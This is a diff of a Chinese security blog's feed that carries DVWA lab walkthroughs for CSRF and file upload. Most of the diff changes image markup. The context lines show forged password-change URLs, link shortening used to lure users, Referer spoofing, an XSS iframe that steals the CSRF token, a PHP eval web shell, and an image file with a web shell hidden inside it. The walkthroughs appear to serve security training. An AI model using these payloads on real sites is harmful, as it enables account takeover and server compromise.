       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-cross-site-request-forgery-csrf/</guid>
       <description>DVWA Cross Site Request Forgery (CSRF) 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-cross-site-request-forgery-csrf">DVWA Cross Site Request Forgery (CSRF)</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志：灰底上的白色 DVWA 字样与绿色弧线"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-cross-site-request-forgery-csrf">DVWA Cross Site Request Forgery (CSRF)</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志：灰底上的白色 DVWA 字样与绿色弧线"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -1782,43 +1714,35 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>观察链接，认为使用get方式提交修改密码参数，只要三个参数符合就可以执行密码修改的操作</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-ce45c1740801.webp">
-        <img src="/images/blog/blog-ce45c1740801.webp"
-             alt="CSRF 页面，地址栏为 password_new=111&amp;password_conf=111&amp;Change=Change#，页面提示 Password Changed."
-             
-             loading="lazy" decoding="async" width="1570" height="579"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-ce45c1740801.webp">
+    <img src="/images/blog/blog-ce45c1740801.webp"
+         alt="CSRF 页面，地址栏为 password_new=111&amp;password_conf=111&amp;Change=Change#，页面提示 Password Changed."
+         
+         loading="lazy" decoding="async" width="1570" height="579"/>
+</a>
 </p>
 <p>2、打开一个新标签页，在地址栏输入 <code>http://dvwa/vulnerabilities/csrf/?password_new=111&amp;password_conf=111&amp;Change=Change#</code> ，回车后，进入DVWA中并提示Password Changed，修改密码成功。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-8914d553be3d.webp">
-        <img src="/images/blog/blog-8914d553be3d.webp"
-             alt="浏览器地址栏里显示构造好的整串 URL"
-             
-             loading="lazy" decoding="async" width="1056" height="112"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-8914d553be3d.webp">
+    <img src="/images/blog/blog-8914d553be3d.webp"
+         alt="浏览器地址栏里显示构造好的整串 URL"
+         
+         loading="lazy" decoding="async" width="1056" height="112"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-1d0c599392cf.webp">
-        <img src="/images/blog/blog-1d0c599392cf.webp"
-             alt="新标签页访问同一 URL，同样提示 Password Changed."
-             
-             loading="lazy" decoding="async" width="1600" height="599"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-1d0c599392cf.webp">
+    <img src="/images/blog/blog-1d0c599392cf.webp"
+         alt="新标签页访问同一 URL，同样提示 Password Changed."
+         
+         loading="lazy" decoding="async" width="1600" height="599"/>
+</a>
 </p>
 <p>3、可以通过将长连接转换为短链接的方法，诱使用户点击链接，通过 <a href="https://uutool.cn/dwz/"target="_blank" rel="noopener noreferrer">在线工具</a> 转换</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7d644579ce14.webp">
-        <img src="/images/blog/blog-7d644579ce14.webp"
-             alt="在线短网址生成器把 CSRF 链接转成 https://3mw.cn/2uuc"
-             
-             loading="lazy" decoding="async" width="1321" height="580"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7d644579ce14.webp">
+    <img src="/images/blog/blog-7d644579ce14.webp"
+         alt="在线短网址生成器把 CSRF 链接转成 https://3mw.cn/2uuc"
+         
+         loading="lazy" decoding="async" width="1321" height="580"/>
+</a>
 </p>
 <h3 id="dvwa-medium-级别-csrf">DVWA Medium 级别 CSRF</h3><p>0、分析网页源代码（路径：“D:\phpstudy_pro\DVWA-master\vulnerabilities\csrf\source\medium.php”）</p>
 <div class="highlight"><div class="chroma">
@@ -1911,90 +1835,72 @@
 </span></span></code></pre></td></tr></table>
 </div>
 </div><p>2、打开新的标签页，使用上面的地址，出现错误提示，密码修改错误</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-f62dd8f75c64.webp">
-        <img src="/images/blog/blog-f62dd8f75c64.webp"
-             alt="参数改成 222 后页面提示 That request didn&rsquo;t look correct."
-             
-             loading="lazy" decoding="async" width="1600" height="599"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f62dd8f75c64.webp">
+    <img src="/images/blog/blog-f62dd8f75c64.webp"
+         alt="参数改成 222 后页面提示 That request didn&rsquo;t look correct."
+         
+         loading="lazy" decoding="async" width="1600" height="599"/>
+</a>
 </p>
 <p>3、打开计算机代理，修改电脑代理服务器IP设置为127.0.0.1，端口设置为8888，BurpSuite调整代理参数与电脑代理一致</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d12441e74bc7.webp">
-        <img src="/images/blog/blog-d12441e74bc7.webp"
-             alt="Edge 设置 → 系统和性能，红框标出「打开计算机的代理设置」"
-             
-             loading="lazy" decoding="async" width="1600" height="930"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d12441e74bc7.webp">
+    <img src="/images/blog/blog-d12441e74bc7.webp"
+         alt="Edge 设置 → 系统和性能，红框标出「打开计算机的代理设置」"
+         
+         loading="lazy" decoding="async" width="1600" height="930"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-cc4c2a5a695f.webp">
-        <img src="/images/blog/blog-cc4c2a5a695f.webp"
-             alt="网络和 Internet 的代理设置：127.0.0.1:8888，并取消勾选「请勿将代理服务器用于本地(Intranet)地址」"
-             
-             loading="lazy" decoding="async" width="1600" height="1021"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-cc4c2a5a695f.webp">
+    <img src="/images/blog/blog-cc4c2a5a695f.webp"
+         alt="网络和 Internet 的代理设置：127.0.0.1:8888，并取消勾选「请勿将代理服务器用于本地(Intranet)地址」"
+         
+         loading="lazy" decoding="async" width="1600" height="1021"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-abe4eef259a9.webp">
-        <img src="/images/blog/blog-abe4eef259a9.webp"
-             alt="Burp 添加代理监听，Bind port 填 8888（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="689"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-abe4eef259a9.webp">
+    <img src="/images/blog/blog-abe4eef259a9.webp"
+         alt="Burp 添加代理监听，Bind port 填 8888（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="689"/>
+</a>
 </p>
 <p>4、正常修改密码的网页，使用BurpSuitePro捕获流量包，发现多出Referer属性信息</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7dc1e22a9cf1.webp">
-        <img src="/images/blog/blog-7dc1e22a9cf1.webp"
-             alt="Burp 拦截到 GET 请求，红框标出 Referer 指向 dvwa 的 CSRF 页面"
-             
-             loading="lazy" decoding="async" width="1600" height="467"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7dc1e22a9cf1.webp">
+    <img src="/images/blog/blog-7dc1e22a9cf1.webp"
+         alt="Burp 拦截到 GET 请求，红框标出 Referer 指向 dvwa 的 CSRF 页面"
+         
+         loading="lazy" decoding="async" width="1600" height="467"/>
+</a>
 </p>
 <p>5、而直接粘贴链接修改密码失败的报文缺少Referer属性信息，右键选择Send to Repeater</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-fedbd23e27f9.webp">
-        <img src="/images/blog/blog-fedbd23e27f9.webp"
-             alt="同一请求的原始头，Cookie 中 security=medium"
-             
-             loading="lazy" decoding="async" width="1600" height="334"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-fedbd23e27f9.webp">
+    <img src="/images/blog/blog-fedbd23e27f9.webp"
+         alt="同一请求的原始头，Cookie 中 security=medium"
+         
+         loading="lazy" decoding="async" width="1600" height="334"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-ab3800686419.webp">
-        <img src="/images/blog/blog-ab3800686419.webp"
-             alt="Burp 右键菜单里选择 Send to Repeater（红条）"
-             
-             loading="lazy" decoding="async" width="1600" height="537"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-ab3800686419.webp">
+    <img src="/images/blog/blog-ab3800686419.webp"
+         alt="Burp 右键菜单里选择 Send to Repeater（红条）"
+         
+         loading="lazy" decoding="async" width="1600" height="537"/>
+</a>
 </p>
 <p>5、打开Repeater选项卡，给Request请求中添加Referer信息，Referer需要包括&quot;dvwa&quot;字段（需要符合同源策略），点击Send发送，修改密码成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-32a1f1e8c300.webp">
-        <img src="/images/blog/blog-32a1f1e8c300.webp"
-             alt="请求头里的 Referer 被改成 dvwa（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="359"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-32a1f1e8c300.webp">
+    <img src="/images/blog/blog-32a1f1e8c300.webp"
+         alt="请求头里的 Referer 被改成 dvwa（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="359"/>
+</a>
 </p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-84ab1ab98d8b.webp">
-        <img src="/images/blog/blog-84ab1ab98d8b.webp"
-             alt="Repeater 发送后，响应页面显示 Password Changed."
-             
-             loading="lazy" decoding="async" width="1600" height="1230"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-84ab1ab98d8b.webp">
+    <img src="/images/blog/blog-84ab1ab98d8b.webp"
+         alt="Repeater 发送后，响应页面显示 Password Changed."
+         
+         loading="lazy" decoding="async" width="1600" height="1230"/>
+</a>
 </p>
 <h3 id="dvwa-high-级别-csrf">DVWA High 级别 CSRF</h3><p>0、分析网页源代码（路径：“D:\phpstudy_pro\DVWA-master\vulnerabilities\csrf\source\high.php”）</p>
 <div class="highlight"><div class="chroma">
@@ -2074,24 +1980,20 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>1、正常修改密码并成功，使用BurpSuitePro捕获流量包，发现仍使用get提交方式，但多了验证参数token</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-80bb8243c23a.webp">
-        <img src="/images/blog/blog-80bb8243c23a.webp"
-             alt="high 级别下的请求带 user_token，红框标出 token 值"
-             
-             loading="lazy" decoding="async" width="1600" height="314"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-80bb8243c23a.webp">
+    <img src="/images/blog/blog-80bb8243c23a.webp"
+         alt="high 级别下的请求带 user_token，红框标出 token 值"
+         
+         loading="lazy" decoding="async" width="1600" height="314"/>
+</a>
 </p>
 <p>2、直接将链接复制粘贴修改密码肯定失败，提示token不正确</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-b93410e1d683.webp">
-        <img src="/images/blog/blog-b93410e1d683.webp"
-             alt="high 级别页面提示 CSRF token is incorrect（红框）"
-             
-             loading="lazy" decoding="async" width="1380" height="837"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-b93410e1d683.webp">
+    <img src="/images/blog/blog-b93410e1d683.webp"
+         alt="high 级别页面提示 CSRF token is incorrect（红框）"
+         
+         loading="lazy" decoding="async" width="1380" height="837"/>
+</a>
 </p>
 <p>有两种方法可以获得token值</p>
 <p>方法一：利用DVWA中储存型XSS漏洞获得网页token</p>
@@ -2106,85 +2008,69 @@
 </span></span><span class="line"><span class="cl">&lt;div&gt;Name:&lt;iframe src=&#39;../csrf&#39; οnlοad=alert(frames[0].document.getElementsByName(&#39;user_token&#39;)[0].value)&gt;&lt;br/&gt;Message:1&lt;br/&gt;&lt;/div&gt;
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-35a8d0542bcb.webp">
-        <img src="/images/blog/blog-35a8d0542bcb.webp"
-             alt="屏幕截图 2024-04-18 190045"
-             
-             loading="lazy" decoding="async" width="1600" height="728"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-35a8d0542bcb.webp">
+    <img src="/images/blog/blog-35a8d0542bcb.webp"
+         alt="屏幕截图 2024-04-18 190045"
+         
+         loading="lazy" decoding="async" width="1600" height="728"/>
+</a>
 </p>
 <p>2、保存文件，打开DVWA High级别下的储存型XSS页面，得到token值</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-40844490e50f.webp">
-        <img src="/images/blog/blog-40844490e50f.webp"
-             alt="dvwa 弹窗显示一段十六进制字符串 8f16e033…，可用于构造 token"
-             
-             loading="lazy" decoding="async" width="1369" height="1073"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-40844490e50f.webp">
+    <img src="/images/blog/blog-40844490e50f.webp"
+         alt="dvwa 弹窗显示一段十六进制字符串 8f16e033…，可用于构造 token"
+         
+         loading="lazy" decoding="async" width="1369" height="1073"/>
+</a>
 </p>
 <p>3、将得到的token替换，BurpSuitePro捕获流量包中原有的token</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-e5be9407e17d.webp">
-        <img src="/images/blog/blog-e5be9407e17d.webp"
-             alt="Repeater 里的 user_token 仍是旧值（红框），security=high"
-             
-             loading="lazy" decoding="async" width="1600" height="384"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-e5be9407e17d.webp">
+    <img src="/images/blog/blog-e5be9407e17d.webp"
+         alt="Repeater 里的 user_token 仍是旧值（红框），security=high"
+         
+         loading="lazy" decoding="async" width="1600" height="384"/>
+</a>
 </p>
 <p>4、发送构造好的数据包，得到响应，密码修改成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-bf8036e9284c.webp">
-        <img src="/images/blog/blog-bf8036e9284c.webp"
-             alt="同步 token 后重放，响应页面显示 Password Changed."
-             
-             loading="lazy" decoding="async" width="1600" height="1165"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-bf8036e9284c.webp">
+    <img src="/images/blog/blog-bf8036e9284c.webp"
+         alt="同步 token 后重放，响应页面显示 Password Changed."
+         
+         loading="lazy" decoding="async" width="1600" height="1165"/>
+</a>
 </p>
 <p>方法二：在BurpSuite安装插件，获取token</p>
 <p>1、安装CSRF Token Tracker插件</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-c8bb295be41f.webp">
-        <img src="/images/blog/blog-c8bb295be41f.webp"
-             alt="Burp Extender 的 BApp Store，红框标出已安装的 CSRF Token Tracker"
-             
-             loading="lazy" decoding="async" width="1600" height="975"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-c8bb295be41f.webp">
+    <img src="/images/blog/blog-c8bb295be41f.webp"
+         alt="Burp Extender 的 BApp Store，红框标出已安装的 CSRF Token Tracker"
+         
+         loading="lazy" decoding="async" width="1600" height="975"/>
+</a>
 </p>
 <p>2、添加一条CSRF Token Tracker规则并勾选，再勾选&quot;根据规则同步requests&quot;</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-0a59613af07a.webp">
-        <img src="/images/blog/blog-0a59613af07a.webp"
-             alt="CSRF Token Tracker 的配置：勾选同步规则，Host 填 dvwa，Name 填 user_token（红框）"
-             
-             loading="lazy" decoding="async" width="1600" height="389"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-0a59613af07a.webp">
+    <img src="/images/blog/blog-0a59613af07a.webp"
+         alt="CSRF Token Tracker 的配置：勾选同步规则，Host 填 dvwa，Name 填 user_token（红框）"
+         
+         loading="lazy" decoding="async" width="1600" height="389"/>
+</a>
 </p>
 <p>3、截获修改密码请求包</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-bf0900167160.webp">
-        <img src="/images/blog/blog-bf0900167160.webp"
-             alt="屏幕截图 2024-06-15 215508"
-             
-             loading="lazy" decoding="async" width="1600" height="470"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-bf0900167160.webp">
+    <img src="/images/blog/blog-bf0900167160.webp"
+         alt="屏幕截图 2024-06-15 215508"
+         
+         loading="lazy" decoding="async" width="1600" height="470"/>
+</a>
 </p>
 <p>4、将抓到的包Send to Repeater，在Repeater页面修改&quot;password_new&quot;和&quot;password_conf&quot;参数，Send后发现token值发生变化，修改密码成功</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-4f2e6afdc25d.webp">
-        <img src="/images/blog/blog-4f2e6afdc25d.webp"
-             alt="Firefox 中经短链触发的请求，响应页面显示 Password Changed."
-             
-             loading="lazy" decoding="async" width="1600" height="625"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-4f2e6afdc25d.webp">
+    <img src="/images/blog/blog-4f2e6afdc25d.webp"
+         alt="Firefox 中经短链触发的请求，响应页面显示 Password Changed."
+         
+         loading="lazy" decoding="async" width="1600" height="625"/>
+</a>
 </p>
 <h3 id="dvwa-impossible-级别-csrf">DVWA Impossible 级别 CSRF</h3><p>0、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -2297,14 +2183,12 @@
       <pubDate>Wed, 25 Sep 2024 12:22:56 +0000</pubDate>
       <guid>https://yuexuan521.github.io/zh/posts/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8-dvwa%E9%80%9A%E5%85%B3%E6%8C%87%E5%8D%97-dvwa-file-upload%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0/</guid>
       <description>DVWA File Upload（文件上传） 的通关记录，包含漏洞原理、利用步骤、Payload 说明与防御要点。</description>
-      <content:encoded><![CDATA[<h2 id="dvwa-file-upload文件上传">DVWA File Upload（文件上传）</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
-        <img src="/images/blog/blog-232c9d97d5fd.webp"
-             alt="DVWA 标志（文章封面）"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
-    </a>
-</div>
+      <content:encoded><![CDATA[<h2 id="dvwa-file-upload文件上传">DVWA File Upload（文件上传）</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-232c9d97d5fd.webp">
+    <img src="/images/blog/blog-232c9d97d5fd.webp"
+         alt="DVWA 标志（文章封面）"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1600" height="1019"/>
+</a>
 </p>
 <hr>
 <p>参考文献</p>
@@ -2426,59 +2310,49 @@
 <pre tabindex="0" class="chroma"><code class="language-php" data-lang="php"><span class="line"><span class="cl"><span class="o">&lt;?</span><span class="nx">php</span> <span class="o">@</span><span class="k">eval</span><span class="p">(</span><span class="nv">$_POST</span><span class="p">[</span><span class="s1">&#39;attack&#39;</span><span class="p">])</span> <span class="cp">?&gt;</span><span class="err">
 </span></span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-4444c900e7bb.webp">
-        <img src="/images/blog/blog-4444c900e7bb.webp"
-             alt="File Upload 页面选中 1.php 上传，提示 ../../hackable/uploads/1.php successfully uploaded!"
-             
-             loading="lazy" decoding="async" width="648" height="321"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-4444c900e7bb.webp">
+    <img src="/images/blog/blog-4444c900e7bb.webp"
+         alt="File Upload 页面选中 1.php 上传，提示 ../../hackable/uploads/1.php successfully uploaded!"
+         
+         loading="lazy" decoding="async" width="648" height="321"/>
+</a>
 </p>
 <p>使用蚁剑连接一句话木马</p>
 <ol>
 <li>
-<p>启动AntSword应用后，在界面的任意空白区域点击鼠标右键，这时会出现一个菜单。在弹出的菜单中，选择「添加数据」选项。 <div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7ee783c95007.webp">
-        <img src="/images/blog/blog-7ee783c95007.webp"
-             alt="屏幕截图 2024-05-11 104500"
-             
-             loading="lazy" decoding="async" width="1188" height="747"/>
-    </a>
-</div>
+<p>启动AntSword应用后，在界面的任意空白区域点击鼠标右键，这时会出现一个菜单。在弹出的菜单中，选择「添加数据」选项。 <a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7ee783c95007.webp">
+    <img src="/images/blog/blog-7ee783c95007.webp"
+         alt="屏幕截图 2024-05-11 104500"
+         
+         loading="lazy" decoding="async" width="1188" height="747"/>
+</a>
 </p>
 </li>
 <li>
-<p>进入到添加数据的页面，根据屏幕提示填写所需的信息。确保每一项必填内容都已正确无误地填写完毕，点击「测试连接」按钮，检查连接是否成功。 <div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-28a0a5c0f73b.webp">
-        <img src="/images/blog/blog-28a0a5c0f73b.webp"
-             alt="屏幕截图 2024-05-11 104740"
-             
-             loading="lazy" decoding="async" width="1169" height="792"/>
-    </a>
-</div>
+<p>进入到添加数据的页面，根据屏幕提示填写所需的信息。确保每一项必填内容都已正确无误地填写完毕，点击「测试连接」按钮，检查连接是否成功。 <a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-28a0a5c0f73b.webp">
+    <img src="/images/blog/blog-28a0a5c0f73b.webp"
+         alt="屏幕截图 2024-05-11 104740"
+         
+         loading="lazy" decoding="async" width="1169" height="792"/>
+</a>
 </p>
 </li>
 <li>
-<p>填写完成后，点击页面中的「添加」按钮，这时候你刚刚输入的信息会被保存为一个新的Shell条目，并能在数据管理列表中看到它。 <div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-7374c95f368a.webp">
-        <img src="/images/blog/blog-7374c95f368a.webp"
-             alt="中国蚁剑的数据管理里新增一条 http://127.0.0.1/DVWA-master/&hellip; 的记录"
-             
-             loading="lazy" decoding="async" width="1194" height="382"/>
-    </a>
-</div>
+<p>填写完成后，点击页面中的「添加」按钮，这时候你刚刚输入的信息会被保存为一个新的Shell条目，并能在数据管理列表中看到它。 <a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-7374c95f368a.webp">
+    <img src="/images/blog/blog-7374c95f368a.webp"
+         alt="中国蚁剑的数据管理里新增一条 http://127.0.0.1/DVWA-master/&hellip; 的记录"
+         
+         loading="lazy" decoding="async" width="1194" height="382"/>
+</a>
 </p>
 </li>
 <li>
-<p>接下来，双击这个新添加的Shell条目，系统将带你进入该Shell对应的文件管理界面，从而可以进一步操作和管理相关文件。 <div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-f3f42cc35185.webp">
-        <img src="/images/blog/blog-f3f42cc35185.webp"
-             alt="蚁剑文件列表打开 uploads 目录，1.php 大小 32 b（红框）"
-             
-             loading="lazy" decoding="async" width="1532" height="529"/>
-    </a>
-</div>
+<p>接下来，双击这个新添加的Shell条目，系统将带你进入该Shell对应的文件管理界面，从而可以进一步操作和管理相关文件。 <a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-f3f42cc35185.webp">
+    <img src="/images/blog/blog-f3f42cc35185.webp"
+         alt="蚁剑文件列表打开 uploads 目录，1.php 大小 32 b（红框）"
+         
+         loading="lazy" decoding="async" width="1532" height="529"/>
+</a>
 </p>
 </li>
 </ol>
@@ -2641,24 +2515,20 @@
 </span></span></span></code></pre></td></tr></table>
 </div>
 </div><p>Medium级别限制上传文件类型只能为JPEG或PNG，同时限制文件大小不能超过100KB。这个时候再上传一句话木马，会提示上传失败。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-d93371c2f6db.webp">
-        <img src="/images/blog/blog-d93371c2f6db.webp"
-             alt="上传被拒：We can only accept JPEG or PNG images."
-             
-             loading="lazy" decoding="async" width="748" height="460"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-d93371c2f6db.webp">
+    <img src="/images/blog/blog-d93371c2f6db.webp"
+         alt="上传被拒：We can only accept JPEG or PNG images."
+         
+         loading="lazy" decoding="async" width="748" height="460"/>
+</a>
 </p>
 <p>2、使用Burp Suite抓取一句话木马文件上传的包，发现上传的PHP文件类型在包里。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-6d6a8460fa4e.webp">
-        <img src="/images/blog/blog-6d6a8460fa4e.webp"
-             alt="Burp 拦截 multipart 请求，红框 filename=&ldquo;1.php&rdquo;"
-             
-             loading="lazy" decoding="async" width="1500" height="1145"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-6d6a8460fa4e.webp">
+    <img src="/images/blog/blog-6d6a8460fa4e.webp"
+         alt="Burp 拦截 multipart 请求，红框 filename=&ldquo;1.php&rdquo;"
+         
+         loading="lazy" decoding="async" width="1500" height="1145"/>
+</a>
 </p>
 <p>修改1.php文件的文件类型为“image/png”，然后Foward。</p>
 <div class="highlight"><div class="chroma">
@@ -2669,24 +2539,20 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">Content-Type: image/png; 
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-92e7dabda7df.webp">
-        <img src="/images/blog/blog-92e7dabda7df.webp"
-             alt="同一请求里红框标出 Content-Type 被改成 image/png"
-             
-             loading="lazy" decoding="async" width="1468" height="819"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-92e7dabda7df.webp">
+    <img src="/images/blog/blog-92e7dabda7df.webp"
+         alt="同一请求里红框标出 Content-Type 被改成 image/png"
+         
+         loading="lazy" decoding="async" width="1468" height="819"/>
+</a>
 </p>
 <p>虽然我们上传的文件是PHP文件，但还是可以通过修改网页HTTP报文中文件类型，来绕过网页白名单检查。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-16fdbca67ea5.webp">
-        <img src="/images/blog/blog-16fdbca67ea5.webp"
-             alt="改包后上传成功，提示 ../../hackable/uploads/1.php successfully uploaded!"
-             
-             loading="lazy" decoding="async" width="757" height="463"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-16fdbca67ea5.webp">
+    <img src="/images/blog/blog-16fdbca67ea5.webp"
+         alt="改包后上传成功，提示 ../../hackable/uploads/1.php successfully uploaded!"
+         
+         loading="lazy" decoding="async" width="757" height="463"/>
+</a>
 </p>
 <h2 id="high">High</h2><p>1、分析网页源代码</p>
 <div class="highlight"><div class="chroma">
@@ -2853,14 +2719,12 @@
 </div>
 </div><p>getimagesize()函数，用于获取图像文件的大小以及相关信息。该函数会检查图片文件头，如果不存在或不是一个有效的图像文件则报错。</p>
 <p>1、我们可以准备一张图片和一句话木马的文件，通过 <code>copy</code> 命令将两个文件合并成一个文件。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-411d92b2fb28.webp">
-        <img src="/images/blog/blog-411d92b2fb28.webp"
-             alt="目录里并排的 muma.php 与 muma.png（图片马）"
-             
-             loading="lazy" decoding="async" width="787" height="57"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-411d92b2fb28.webp">
+    <img src="/images/blog/blog-411d92b2fb28.webp"
+         alt="目录里并排的 muma.php 与 muma.png（图片马）"
+         
+         loading="lazy" decoding="async" width="787" height="57"/>
+</a>
 </p>
 <div class="highlight"><div class="chroma">
 <table class="lntable"><tr><td class="lntd">
@@ -2870,33 +2734,27 @@
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">copy muma.png/b + muma.php/a 1.png
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/blog/blog-47f67eca4a27.webp">
-        <img src="/images/blog/blog-47f67eca4a27.webp"
-             alt="屏幕截图 2024-06-23 155102"
-             
-             loading="lazy" decoding="async" width="1028" height="89"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/blog/blog-47f67eca4a27.webp">
+    <img src="/images/blog/blog-47f67eca4a27.webp"
+         alt="屏幕截图 2024-06-23 155102"
+         
+         loading="lazy" decoding="async" width="1028" height="89"/>
+</a>
 </p>
-<p><div class="post-img-view">
